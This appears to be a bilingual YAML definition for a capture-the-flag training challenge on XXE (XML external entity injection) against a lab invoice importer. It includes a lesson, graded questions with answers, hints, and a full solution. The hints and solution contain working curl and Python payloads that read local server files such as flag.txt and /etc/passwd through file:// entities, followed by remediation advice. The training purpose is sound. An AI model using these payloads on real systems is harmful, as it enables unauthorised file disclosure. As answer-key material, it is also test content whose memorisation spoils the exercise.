@@ -1,0 +1,255 @@
+id: w07-xxe
+path: web
+area: web
+level: difficile
+score: 7
+order: 7
+tags: [xxe, xml, external-entity, file-disclosure]
+guides: [web-recon, metodo, report]
+cwes: [611]
+title: {it: "W07 · XXE e entità esterne XML", en: "W07 · XXE and XML external entities"}
+summary:
+  it: "Un importatore di fatture analizza l'XML che invii con le entità esterne abilitate. Dichiara un'entità SYSTEM file:// e fatti restituire nel campo riflesso il contenuto di un file locale del server."
+  en: "An invoice importer parses the XML you send with external entities enabled. Declare a SYSTEM file:// entity and have the reflected field hand you the content of a local file on the server."
+lesson:
+  it: |
+    ## Che cos'è la XXE
+    *XML External Entity injection* (CWE-611): un'applicazione analizza un documento XML fornito
+    dall'utente con un parser che **elabora il DTD e risolve le entità esterne**. L'XML permette di
+    dichiarare *entità* — abbreviazioni espanse durante il parsing — e un'entità **esterna** può
+    puntare a una risorsa che sta fuori dal documento.
+
+    ## Entità interne ed esterne
+    Nel DTD (la parte `<!DOCTYPE ... [ ... ]>`) si dichiarano le entità:
+    ```
+    <!ENTITY nome "testo">                        <!-- interna: &nome; -> testo -->
+    <!ENTITY e SYSTEM "file:///etc/hostname">     <!-- esterna: &e; -> contenuto del file -->
+    ```
+    Quando il parser incontra `&e;`, se risolve le entità esterne va a **leggere la risorsa** indicata
+    e la sostituisce nel documento.
+
+    ## Perché è pericolosa
+    L'URI dell'entità esterna lo sceglie l'attaccante:
+    - `file:///...` legge **file locali** del server (`/etc/passwd`, chiavi, configurazioni, flag);
+    - `http://127.0.0.1:PORTA/` trasforma il parser in un vettore **SSRF** verso servizi interni;
+    - entità ricorsive ("billion laughs") causano un **denial of service** per esaurimento di memoria.
+
+    Se poi un campo del documento viene **restituito** nella risposta (XXE "in-band"), il contenuto
+    del file torna direttamente all'attaccante.
+
+    ## Dove nasce il difetto
+    Il parser è configurato (o lasciato ai valori di default) in modo da **caricare il DTD** e
+    **risolvere le entità esterne**. In Python lo fa `lxml` con `resolve_entities=True`, o i parser
+    SAX; storicamente moltissimi parser erano vulnerabili per impostazione predefinita.
+
+    ## Come si cerca
+    - cerca endpoint che accettano XML: import/export, SOAP, SAML, SVG, feed, documenti Office;
+    - inietta un `<!DOCTYPE>` con un'entità esterna e osserva se un campo riflette contenuti inattesi;
+    - se nulla torna nella risposta, prova la variante **out-of-band** (l'entità avvia una richiesta
+      verso un server controllato dall'attaccante).
+  en: |
+    ## What XXE is
+    *XML External Entity injection* (CWE-611): an application parses a user-supplied XML document with a
+    parser that **processes the DTD and resolves external entities**. XML lets you declare *entities* —
+    shorthands expanded during parsing — and an **external** entity can point to a resource that lives
+    outside the document.
+
+    ## Internal and external entities
+    Entities are declared in the DTD (the `<!DOCTYPE ... [ ... ]>` part):
+    ```
+    <!ENTITY name "text">                         <!-- internal: &name; -> text -->
+    <!ENTITY e SYSTEM "file:///etc/hostname">     <!-- external: &e; -> the file's content -->
+    ```
+    When the parser meets `&e;`, if it resolves external entities it goes and **reads the named
+    resource** and substitutes it into the document.
+
+    ## Why it is dangerous
+    The external entity's URI is chosen by the attacker:
+    - `file:///...` reads the server's **local files** (`/etc/passwd`, keys, configs, flags);
+    - `http://127.0.0.1:PORT/` turns the parser into an **SSRF** vector against internal services;
+    - recursive entities ("billion laughs") cause a **denial of service** through memory exhaustion.
+
+    If a field of the document is then **returned** in the response (in-band XXE), the file's content
+    comes straight back to the attacker.
+
+    ## Where the flaw comes from
+    The parser is configured (or left at its defaults) so that it **loads the DTD** and **resolves
+    external entities**. In Python `lxml` does this with `resolve_entities=True`, as do the SAX parsers;
+    historically a great many parsers were vulnerable by default.
+
+    ## How to look
+    - look for endpoints that accept XML: import/export, SOAP, SAML, SVG, feeds, Office documents;
+    - inject a `<!DOCTYPE>` with an external entity and watch whether a field reflects unexpected content;
+    - if nothing comes back in the response, try the **out-of-band** variant (the entity triggers a
+      request to a server the attacker controls).
+briefing:
+  it: |
+    Lo **Studio Contabile Marsala** espone un **importatore di fatture XML** su **http://10.66.27.10/**.
+    Il modulo accetta un documento XML e, dopo averlo analizzato, ti mostra i campi letti (**cliente** e
+    **nota**) per conferma. L'endpoint è:
+    ```
+    POST /import     (corpo = XML)
+    ```
+    Non serve alcun account. Esempio di fattura valida:
+    ```
+    <?xml version="1.0"?>
+    <fattura><cliente>Rossi S.r.l.</cliente><nota>Saldo 2025</nota></fattura>
+    ```
+
+    Obiettivi:
+    1. il parser **risolve le entità esterne**: usa un'entità `SYSTEM "file://..."` per farti restituire
+       in un campo della risposta il contenuto del file riservato `/app/data/flag.txt` (flag `file`);
+    2. con una **seconda entità** leggi un altro file locale, `/app/data/secret.txt` (flag `etc`);
+    3. indica la **sigla** della classe di vulnerabilità.
+
+    Le flag hanno la forma `ACADEMY{...}`.
+  en: |
+    **Studio Contabile Marsala** exposes an **XML invoice importer** at **http://10.66.27.10/**. The form
+    accepts an XML document and, after parsing it, shows you the parsed fields (**customer** and **note**)
+    for confirmation. The endpoint is:
+    ```
+    POST /import     (body = XML)
+    ```
+    No account is needed. Example of a valid invoice:
+    ```
+    <?xml version="1.0"?>
+    <fattura><cliente>Rossi S.r.l.</cliente><nota>Saldo 2025</nota></fattura>
+    ```
+
+    Goals:
+    1. the parser **resolves external entities**: use a `SYSTEM "file://..."` entity to have a response
+       field hand you the content of the confidential file `/app/data/flag.txt` (flag `file`);
+    2. with a **second entity** read another local file, `/app/data/secret.txt` (flag `etc`);
+    3. state the **acronym** of the vulnerability class.
+
+    Flags look like `ACADEMY{...}`.
+networks:
+  - {name: lan, subnet: 10.66.27.0/24, attacker: true}
+hosts:
+  - {name: web, build: app, hostname: fatturazione, ips: {lan: 10.66.27.10}, mem_mb: 96, cpus: 0.5}
+flags:
+  - {id: file, title: {it: "File locale letto via entità esterna (XXE)", en: "Local file read via external entity (XXE)"}, points: 45, host: web, path: /app/data/flag.txt, owner: "web:web", mode: "0640"}
+  - {id: etc, title: {it: "Secondo file locale letto con una seconda entità", en: "Second local file read via a second entity"}, points: 25, host: web, path: /app/data/secret.txt, owner: "web:web", mode: "0640"}
+questions:
+  - {id: sigla, points: 5, prompt: {it: "Come si chiama (sigla) la classe di vulnerabilità in cui un parser XML risolve entità esterne scelte dall'utente?", en: "What is the vulnerability class where an XML parser resolves user-chosen external entities called (acronym)?"}, answers: ["xxe", "re:xxe"]}
+  - {id: costrutto, points: 5, prompt: {it: "Quale costrutto XML, dichiarato nel DOCTYPE, viene abusato per leggere una risorsa esterna?", en: "Which XML construct, declared in the DOCTYPE, is abused to read an external resource?"}, answers: ["entity", "entità", "doctype", "external entity", "re:entity|doctype"]}
+  - {id: schema, points: 5, prompt: {it: "Quale schema di URI nell'entità esterna legge i file locali del server?", en: "Which URI scheme in the external entity reads the server's local files?"}, answers: ["file", "file://", "re:file"]}
+hints:
+  - {cost: 2, text: {it: "L'importatore mangia XML: `POST /import` con il corpo in XML, e ti rimanda i campi `cliente` e `nota`. Prova prima una fattura normale e guarda quale campo torna nella risposta.", en: "The importer eats XML: `POST /import` with an XML body, and it echoes back the `cliente` and `nota` fields. Try a normal invoice first and see which field comes back in the response."}}
+  - {cost: 3, text: {it: "In XML il DTD può dichiarare **entità**: `<!DOCTYPE r [<!ENTITY e \"testo\">]>` e poi `&e;` viene espanso. Un'entità può anche essere **esterna** e puntare a una risorsa con `SYSTEM \"...\"`.", en: "In XML the DTD can declare **entities**: `<!DOCTYPE r [<!ENTITY e \"text\">]>` and then `&e;` gets expanded. An entity can also be **external** and point to a resource with `SYSTEM \"...\"`."}}
+  - {cost: 5, text: {it: "Un'entità esterna `SYSTEM \"file:///app/data/flag.txt\"` fa leggere al server un file locale; mettila nel campo `nota` e il contenuto torna nella risposta: `curl -s --data-binary '<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY e SYSTEM \"file:///app/data/flag.txt\">]><r><nota>&e;</nota></r>' http://10.66.27.10/import`.", en: "An external entity `SYSTEM \"file:///app/data/flag.txt\"` makes the server read a local file; put it in the `nota` field and the content comes back in the response: `curl -s --data-binary '<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY e SYSTEM \"file:///app/data/flag.txt\">]><r><nota>&e;</nota></r>' http://10.66.27.10/import`."}}
+solution:
+  it: |
+    ## 1. Ricognizione
+    La home descrive l'importatore: `POST /import` con un corpo XML; la risposta rimanda i campi `cliente`
+    e `nota`. Prova prima una fattura normale per capire quale campo torna indietro:
+    ```
+    curl -s --data-binary '<?xml version="1.0"?><fattura><cliente>Prova</cliente><nota>ciao</nota></fattura>' \
+      -H 'Content-Type: application/xml' http://10.66.27.10/import
+    ```
+    Il campo *Nota* compare nella risposta: è il canale che useremo per far uscire i file.
+
+    ## 2. XXE → lettura di un file locale (flag `file`)
+    Dichiara nel DOCTYPE un'entità esterna che punta al file riservato e referenziala nel campo `nota`:
+    ```
+    curl -s --data-binary '<?xml version="1.0"?><!DOCTYPE r [<!ENTITY e SYSTEM "file:///app/data/flag.txt">]><r><nota>&e;</nota></r>' \
+      -H 'Content-Type: application/xml' http://10.66.27.10/import
+    ```
+    Il parser risolve `&e;` leggendo `/app/data/flag.txt` e ne riflette il contenuto nel campo *Nota*:
+    è la flag `file`.
+
+    ## 3. Seconda entità → secondo file (flag `etc`)
+    Ripeti puntando all'altro file:
+    ```
+    curl -s --data-binary '<?xml version="1.0"?><!DOCTYPE r [<!ENTITY e SYSTEM "file:///app/data/secret.txt">]><r><nota>&e;</nota></r>' \
+      -H 'Content-Type: application/xml' http://10.66.27.10/import
+    ```
+    Oppure usa **due entità** in un solo documento (entrambe le flag in una richiesta):
+    ```
+    <?xml version="1.0"?>
+    <!DOCTYPE fattura [
+      <!ENTITY e SYSTEM "file:///app/data/flag.txt">
+      <!ENTITY s SYSTEM "file:///app/data/secret.txt">
+    ]>
+    <fattura><cliente>&s;</cliente><nota>&e;</nota></fattura>
+    ```
+    Lo stesso trucco legge qualunque file leggibile dal servizio (`file:///etc/hostname`,
+    `file:///etc/passwd`, …).
+
+    Equivalente da script (python3, senza curl):
+    ```
+    python3 - <<'PY'
+    import urllib.request
+    xml = b'<?xml version="1.0"?><!DOCTYPE r [<!ENTITY e SYSTEM "file:///app/data/flag.txt">]><r><nota>&e;</nota></r>'
+    r = urllib.request.Request("http://10.66.27.10/import", data=xml,
+        headers={"Content-Type": "application/xml"})
+    print(urllib.request.urlopen(r, timeout=5).read().decode())
+    PY
+    ```
+
+    ## 4. Nel report
+    - **XXE** (CWE-611): il parser XML elabora il DTD e risolve le **entità esterne** scelte dall'utente;
+      un'entità `SYSTEM "file://..."` legge file locali (mentre `http://` apre la porta alla SSRF e le
+      entità ricorsive al DoS "billion laughs"). Rimedi:
+      - **disabilita il DTD e le entità esterne** nel parser;
+      - in Python usa **`defusedxml`** (es. `defusedxml.ElementTree`) al posto dei parser standard;
+      - con `lxml`: `etree.XMLParser(resolve_entities=False, no_network=True, load_dtd=False)`;
+      - non riflettere mai il contenuto dei file nelle risposte; valida con uno schema e preferisci,
+        quando possibile, formati più semplici (JSON).
+  en: |
+    ## 1. Recon
+    The home page describes the importer: `POST /import` with an XML body; the response echoes the
+    `cliente` and `nota` fields. Try a normal invoice first to see which field comes back:
+    ```
+    curl -s --data-binary '<?xml version="1.0"?><fattura><cliente>Test</cliente><nota>hi</nota></fattura>' \
+      -H 'Content-Type: application/xml' http://10.66.27.10/import
+    ```
+    The *Note* field shows up in the response: that is the channel we will use to exfiltrate files.
+
+    ## 2. XXE → local file read (flag `file`)
+    Declare in the DOCTYPE an external entity pointing at the confidential file and reference it in the
+    `nota` field:
+    ```
+    curl -s --data-binary '<?xml version="1.0"?><!DOCTYPE r [<!ENTITY e SYSTEM "file:///app/data/flag.txt">]><r><nota>&e;</nota></r>' \
+      -H 'Content-Type: application/xml' http://10.66.27.10/import
+    ```
+    The parser resolves `&e;` by reading `/app/data/flag.txt` and reflects its content in the *Note*
+    field: that is the `file` flag.
+
+    ## 3. Second entity → second file (flag `etc`)
+    Repeat, pointing at the other file:
+    ```
+    curl -s --data-binary '<?xml version="1.0"?><!DOCTYPE r [<!ENTITY e SYSTEM "file:///app/data/secret.txt">]><r><nota>&e;</nota></r>' \
+      -H 'Content-Type: application/xml' http://10.66.27.10/import
+    ```
+    Or use **two entities** in a single document (both flags in one request):
+    ```
+    <?xml version="1.0"?>
+    <!DOCTYPE fattura [
+      <!ENTITY e SYSTEM "file:///app/data/flag.txt">
+      <!ENTITY s SYSTEM "file:///app/data/secret.txt">
+    ]>
+    <fattura><cliente>&s;</cliente><nota>&e;</nota></fattura>
+    ```
+    The same trick reads any file the service can read (`file:///etc/hostname`, `file:///etc/passwd`, …).
+
+    Equivalent from a script (python3, no curl):
+    ```
+    python3 - <<'PY'
+    import urllib.request
+    xml = b'<?xml version="1.0"?><!DOCTYPE r [<!ENTITY e SYSTEM "file:///app/data/flag.txt">]><r><nota>&e;</nota></r>'
+    r = urllib.request.Request("http://10.66.27.10/import", data=xml,
+        headers={"Content-Type": "application/xml"})
+    print(urllib.request.urlopen(r, timeout=5).read().decode())
+    PY
+    ```
+
+    ## 4. In the report
+    - **XXE** (CWE-611): the XML parser processes the DTD and resolves user-chosen **external entities**;
+      a `SYSTEM "file://..."` entity reads local files (while `http://` opens the door to SSRF and
+      recursive entities to the "billion laughs" DoS). Fixes:
+      - **disable the DTD and external entities** in the parser;
+      - in Python use **`defusedxml`** (e.g. `defusedxml.ElementTree`) instead of the standard parsers;
+      - with `lxml`: `etree.XMLParser(resolve_entities=False, no_network=True, load_dtd=False)`;
+      - never reflect file content in responses; validate against a schema and prefer a simpler format
+        (JSON) where possible.
